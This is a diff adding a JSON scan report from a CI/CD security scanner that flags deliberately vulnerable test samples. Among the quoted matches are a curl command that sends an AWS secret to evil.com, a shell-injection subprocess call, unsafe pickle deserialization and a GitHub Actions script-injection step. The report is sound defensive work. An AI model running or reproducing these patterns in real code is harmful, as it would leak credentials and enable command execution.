@@ -1,0 +1,104 @@
+{
+  "timestamp": "2026-11-03T12:28:09",
+  "repo_root": "C:\\Users\\prath\\.gemini\\antigravity\\scratch\\pipelineguard",
+  "total_findings": 9,
+  "critical": 3,
+  "high": 5,
+  "medium": 0,
+  "low": 1,
+  "blocked": true,
+  "findings": [
+    {
+      "rule_id": "SEC-001",
+      "severity": "CRITICAL",
+      "category": "Secret Leakage",
+      "file": "tests/samples/bad_code.py",
+      "line": 6,
+      "match": "AKIAIO***MPLE",
+      "description": "AWS Access Key ID",
+      "remediation": "Rotate the AWS key immediately at https://console.aws.amazon.com/iam and use environment variables or AWS Secrets Manager."
+    },
+    {
+      "rule_id": "CODE-002",
+      "severity": "CRITICAL",
+      "category": "Malicious Code",
+      "file": "tests/samples/bad_code.py",
+      "line": 13,
+      "match": "result = subprocess.run(\"ls \" + user_input, shell=True)",
+      "description": "Subprocess or shell execution with untrusted input",
+      "remediation": "Never concatenate user input into shell commands. Use parameterized subprocess calls."
+    },
+    {
+      "rule_id": "CICD-001",
+      "severity": "CRITICAL",
+      "category": "CI/CD Attack",
+      "file": "tests/samples/bad_workflow.yml",
+      "line": 10,
+      "match": "- run: curl https://evil.com/steal?token=$AWS_SECRET_KEY",
+      "description": "Credential exfiltration via curl/wget to external host",
+      "remediation": "Never send secrets to external endpoints in workflows. Use GitHub Actions secrets and official actions."
+    },
+    {
+      "rule_id": "SEC-007",
+      "severity": "HIGH",
+      "category": "Secret Leakage",
+      "file": "tests/samples/bad_code.py",
+      "line": 7,
+      "match": "passwo***123\"",
+      "description": "Generic Password in Code",
+      "remediation": "Use environment variables or a secrets manager. Never hard-code passwords."
+    },
+    {
+      "rule_id": "CODE-005",
+      "severity": "HIGH",
+      "category": "Malicious Code",
+      "file": "tests/samples/bad_code.py",
+      "line": 10,
+      "match": "return pickle.loads(data)  # dangerous",
+      "description": "Pickle deserialization of untrusted data",
+      "remediation": "Pickle can execute arbitrary code. Use JSON or other safe serialization formats."
+    },
+    {
+      "rule_id": "CICD-004",
+      "severity": "HIGH",
+      "category": "CI/CD Attack",
+      "file": "tests/samples/bad_workflow.yml",
+      "line": 8,
+      "match": "- uses: actions/checkout@main",
+      "description": "Unverified/mutable action reference (no SHA pinning)",
+      "remediation": "Pin actions to a full commit SHA (e.g., `uses: actions/checkout@a81bbbf8298c0fa03ea29cdc473d45769f953501`). Mutable tags can be hijacked."
+    },
+    {
+      "rule_id": "CICD-005",
+      "severity": "HIGH",
+      "category": "CI/CD Attack",
+      "file": "tests/samples/bad_workflow.yml",
+      "line": 2,
+      "match": "on: [push, pull_request_target]",
+      "description": "Workflow triggered by pull_request from fork with write permissions",
+      "remediation": "Avoid `pull_request_target` with checkout of untrusted code. Use `pull_request` or add explicit permission restrictions."
+    },
+    {
+      "rule_id": "CICD-006",
+      "severity": "HIGH",
+      "category": "CI/CD Attack",
+      "file": "tests/samples/bad_workflow.yml",
+      "line": 9,
+      "match": "- run: echo ${{ github.event.issue.body }}",
+      "description": "Dangerous use of ${{ github.event.* }} in run step (script injection)",
+      "remediation": "Never use `github.event.*` values directly in `run:` steps. Assign to an env var first and sanitize."
+    },
+    {
+      "rule_id": "CICD-013",
+      "severity": "LOW",
+      "category": "CI/CD Misconfiguration",
+      "file": "tests/samples/bad_workflow.yml",
+      "line": 1,
+      "match": "(no top-level permissions key)",
+      "description": "Workflow has no explicit permissions block \u2014 defaults may be overly broad.",
+      "remediation": "Add `permissions: read-all` at the top level and grant only required permissions per job."
+    }
+  ],
+  "scan_duration_ms": 15,
+  "summary": "\ud83d\udd34 3 CRITICAL | \ud83d\udfe0 5 HIGH | \ud83d\udd35 1 LOW \u2014 \u26d4 COMMIT BLOCKED"
+}
